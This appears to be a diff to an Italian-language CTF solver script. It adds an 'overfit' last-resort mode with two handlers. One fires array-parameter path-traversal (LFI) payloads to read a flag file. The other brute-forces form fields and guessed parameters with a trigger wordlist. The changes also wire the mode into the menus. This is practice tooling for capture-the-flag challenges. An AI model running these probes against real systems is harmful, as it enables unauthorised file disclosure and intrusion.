@@ -4380,6 +4380,9 @@ def _guided_menu(alts, mode, recon=None):
     for i, a in enumerate(alts, 1):
         tag = "" if a.get("run") else "   (solo passi manuali)"
         print(f"  {i:>2}. {a['t']}{tag}")
+    if mode == "web":
+        print("\n  se e' una CTF ostica che non esce con nessuna pista, ULTIMA RISORSA:")
+        print("     ./solver overfit '<url>'    (prova gli exploit per-forma-nota uno a uno)")
     if not sys.stdin.isatty():         # non interattivo: stampa tutti i passi e basta
         for i, a in enumerate(alts, 1):
             _print_alt(i, a)
@@ -5806,6 +5809,99 @@ def t_pow(prefix=None, algo="md5", nbytes="20"):
             return s.hex()
 
 
+# ============================================================================
+# SEZIONE OVERFIT (casi specifici) — QUARANTENA, FUORI dal motore generale.
+# NIENTE di qui entra in _auto_solve: la generalizzazione del solver resta pulita.
+# Ultima risorsa quando l'autosolve generale non trova la flag: prova UNO A UNO
+# exploit legati a una FORMA-DI-CHALLENGE nota. Restano leciti: Python stdlib,
+# deterministici, nessuna comunicazione, e MAI una flag hardcodata (la flag si
+# recupera a runtime dalla risposta del sito). E' ammesso un valore/pattern specifico
+# (es. un path di traversal o una parola-chiave da provare), mai il segreto/flag.
+# Per aggiungere un caso:  @overfit("nome", "cosa prova") def _of_x(url, grab): ...
+# ============================================================================
+OVERFIT = []
+
+
+def overfit(name, desc):
+    def deco(fn):
+        OVERFIT.append((name, desc, fn))
+        return fn
+    return deco
+
+
+@overfit("array-param LFI", "parametro passato come ARRAY (id[]=../../flag) per aggirare un "
+         "filtro che scorre i caratteri; flag spesso dentro <img src=data:...;base64,>")
+def _of_array_lfi(url, grab):
+    base = url.split("?")[0].rstrip("/")
+    key = "id"
+    m = re.search(r'[?&](\w+)=', url)
+    if m:
+        key = m.group(1)
+    bases = list(dict.fromkeys([base, urllib.parse.urljoin(base + "/", "nft")]))
+    for b in bases:
+        for depth in range(1, 7):
+            u = b + "?" + urllib.parse.urlencode({key + "[]": "../" * depth + "flag"})
+            _, _, bb, _ = http(u, note="overfit array-lfi", timeout=8)
+            bb = bb or ""
+            grab(bb, "overfit array-lfi")
+            for blob in re.findall(r'data:[^;,]*;base64,\s*([A-Za-z0-9+/=]+)', bb):
+                try:
+                    grab(base64.b64decode(blob + "===").decode("utf-8", "replace"), "overfit array-lfi b64")
+                except Exception:
+                    pass
+
+
+@overfit("say-the-word", "un form/param sblocca la flag con un VALORE atteso: prova una piccola "
+         "wordlist di parole-trigger sui campi del form E su nomi-param dall'hostname (es. 'gabibbo says')")
+def _of_say_the_word(url, grab):
+    words = ["angry", "admin", "yes", "true", "si", "ok", "please", "flag", "arrabbiato",
+             "happy", "sad", "1", "on", "enable", "open"]
+    inv = inventory(crawl(url)[0])
+    for f in inv["forms"]:                            # 1) via form rilevati
+        names = [n for n, ty, _ in f["fields"] if n and ty not in ("submit", "button", "reset", "image", "file")]
+        if not names or len(names) > 3:
+            continue
+        base = {n: v for n, _, v in f["fields"]}
+        for w in words:
+            _, _, bb, _ = _submit(f, dict(base, **{n: w for n in names}), f"overfit say '{w}'")
+            grab(bb or "", f"overfit say-the-word form '{w}'")
+    base_url = url.split("?")[0]                       # 2) raw POST/GET su nomi-param candidati
+    host = urllib.parse.urlsplit(url).hostname or ""
+    host_tokens = re.findall(r'[a-z]{3,}', host.split(".")[0])
+    params = list(dict.fromkeys(host_tokens + ["say", "word", "mood", "answer", "msg",
+                                               "cmd", "action", "input", "v", "q", "name"]))
+    for p in params:
+        for w in words:
+            _, _, bb, _ = http(base_url, data={p: w}, note=f"overfit say {p}={w}", timeout=6)
+            grab(bb or "", f"overfit say-the-word {p}={w}")
+
+
+def t_overfit(url=None):
+    """QUARANTENA / ultima risorsa: prova gli exploit per-forma-di-challenge NOTA, uno a uno.
+    Da usare quando './solver auto' non trova la flag su una CTF ostica. NIENTE di qui e'
+    generale: ogni handler mira a una forma specifica. Lecito (stdlib, no-IA, nessuna flag
+    hardcodata). Aggiungi nuovi casi nella sezione OVERFIT."""
+    url = url if url is not None else ask("URL: ")
+    if not url:
+        return
+    if not re.match(r'^https?://', url):
+        url = "http://" + url
+    got = set()
+    grab = _grab(got)
+    print(f"\n  [OVERFIT] {len(OVERFIT)} casi specifici, provati UNO A UNO su {url}\n")
+    for name, desc, fn in OVERFIT:
+        print(f"  -- {name}: {desc}")
+        try:
+            fn(url, grab)
+        except Exception as e:
+            print(f"     (saltato: {e})")
+        if got:
+            print(f"\n  [OVERFIT] FLAG dal caso '{name}'")
+            return
+    print("\n  nessun caso specifico ha funzionato: e' una forma nuova. Aggiungi un handler")
+    print("  nella sezione OVERFIT del solver (@overfit) e riprova.")
+
+
 TOOLS = [
     ("pow", "Proof-of-work: stringa con hash(hex) che inizia per PREFISSO (md5/sha1/sha256)", t_pow),
     ("auto", "Analisi automatica completa (URL -> tutto)", t_auto),
@@ -5831,6 +5927,7 @@ TOOLS = [
     ("harden", "Hardening sistema (sezione dedicata)", t_harden),
     ("audit", "Audit hardening read-only (SUID/sudo/porte/docker)", harden_audit),
     ("scenari", "Scenari non coperti: genera script-base guidato (web+hardening)", t_scenari),
+    ("overfit", "QUARANTENA: prova exploit per-challenge NOTA uno a uno (ultima risorsa)", t_overfit),
 ]
 CLI = {name: fn for name, _, fn in TOOLS}
 LABEL = {name: label for name, label, _ in TOOLS}
@@ -5860,6 +5957,7 @@ HINTS = {
     "harden": "esercizi di hardening: comandi Debian + GENERA lo script bash di consegna (g)",
     "audit": "fotografa la sicurezza del sistema (SUID, sudo, porte, docker...) senza toccare nulla",
     "scenari": "tecnica non tra gli automatici? genera uno script-base guidato da adattare",
+    "overfit": "l'autosolve generale ha fallito su una CTF ostica? prova gli exploit per-forma-nota uno a uno (quarantena, non generale)",
 }
 
 # menu raggruppato per categoria
@@ -5871,6 +5969,7 @@ GROUPS = [
     ("Logica, richieste, brute", ["req", "redir", "brute", "race", "oob", "pow", "decode"]),
     ("Hardening di sistema", ["harden", "audit"]),
     ("Scenari non coperti (script-base guidati)", ["scenari"]),
+    ("Ultima risorsa (casi specifici, fuori dal motore generale)", ["overfit"]),
 ]
 
 
